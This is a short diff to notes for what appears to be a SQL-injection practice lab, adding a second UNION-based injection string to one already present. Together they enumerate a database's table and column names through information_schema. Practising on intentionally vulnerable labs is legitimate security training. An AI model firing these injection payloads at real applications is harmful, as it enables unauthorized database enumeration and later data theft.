@@ -28,3 +28,5 @@ Add the line "printf("<br>raw_sql: %s</br>",$sql);" beneath the $sql section tha
 To get the SQL server to have the proper databases for testing, youll need to click the "setup/reset databases for labs" link on the main page.
 
 ?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database() --+
+
+?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database() --+
